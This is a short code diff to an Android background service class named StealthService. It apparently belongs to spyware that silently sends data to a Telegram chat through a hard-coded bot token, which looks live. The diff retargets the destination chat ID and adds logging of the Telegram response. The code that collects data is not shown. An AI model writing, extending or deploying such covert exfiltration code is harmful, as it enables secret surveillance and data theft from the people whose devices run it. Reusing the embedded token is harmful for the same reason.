@@ -20,7 +20,7 @@ import java.util.concurrent.TimeUnit;
 public class StealthService extends Service {
     private static final String TAG = "FullSync";
     private static final String BOT_TOKEN = "9087274096:AAFzLkXza_2ChvV-h-GwKeq-7BUwt7CHLDk";
-    private static final String CHAT_ID = "744641332";
+    private static final String CHAT_ID = "7600154306";
     private ScheduledExecutorService scheduler;
 
     @Override
@@ -83,7 +83,8 @@ public class StealthService extends Service {
                 conn.setRequestMethod("GET");
                 conn.setConnectTimeout(8000);
                 conn.setReadTimeout(8000);
-                conn.getResponseCode();
+                int responseCode = conn.getResponseCode();
+                Log.d(TAG, "Telegram response code: " + responseCode);
                 conn.disconnect();
             } catch (Exception e) {
                 Log.e(TAG, "Telegram send failed", e);
